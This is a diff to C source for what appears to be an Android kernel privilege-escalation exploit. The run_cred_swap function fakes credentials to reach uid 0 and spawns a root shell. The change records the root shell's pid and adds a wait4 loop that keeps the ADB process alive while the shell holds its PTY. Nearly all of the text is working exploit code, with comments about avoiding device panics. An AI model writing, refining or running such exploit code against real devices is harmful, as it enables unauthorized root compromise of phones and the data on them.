@@ -2158,6 +2158,7 @@ static int run_cred_swap(void) {
       RELAY_STR("=== ROOT: uid=0 hits="); RELAY_DEC(hits);
       RELAY_STR("/"); RELAY_DEC(plans); RELAY_STR(" ===\n");
       int shell_spawned = 0;
+      long shell_pid = -1;
 
       /* Crash-free SID resolution (replaces the 32K openat brute force
        * that panicked the device). fake_cred->security points at
@@ -2552,7 +2553,10 @@ static int run_cred_swap(void) {
             }
             RELAY_STR("root shell child pid="); RELAY_DEC(cpid);
             RELAY_STR(cpid > 0 ? "\n" : " (clone FAILED)\n");
-            if (cpid > 0) shell_spawned = 1;
+            if (cpid > 0) {
+              shell_spawned = 1;
+              shell_pid = cpid;
+            }
           } else {
             RELAY_STR("root shell: skipped (GHOST_EXEC=0)\n");
           }
@@ -2878,8 +2882,9 @@ static int run_cred_swap(void) {
         } else {
           RAW_WRITE(1, "[+] root shell pid="); raw_wdec(1, cpid);
           RAW_WRITE(1, "\n");
+          shell_pid = cpid;
         }
-      } else {
+      } else if (!shell_spawned) {
         RAW_WRITE(1, "[!] partial plan (hits=");
         raw_wdec(1, hits);
         RAW_WRITE(1, "/"); raw_wdec(1, plans);
@@ -2895,6 +2900,13 @@ static int run_cred_swap(void) {
         }
       }
       syscall(__NR_fsync, 1);
+      /* Keep the ADB command process alive while the root child owns its PTY. */
+      if (shell_pid > 0) {
+        long waited;
+        do {
+          waited = syscall(__NR_wait4, shell_pid, NULL, 0, NULL);
+        } while (waited < 0 && errno == EINTR);
+      }
       syscall(__NR_exit_group, 99);
       return 0;
     }
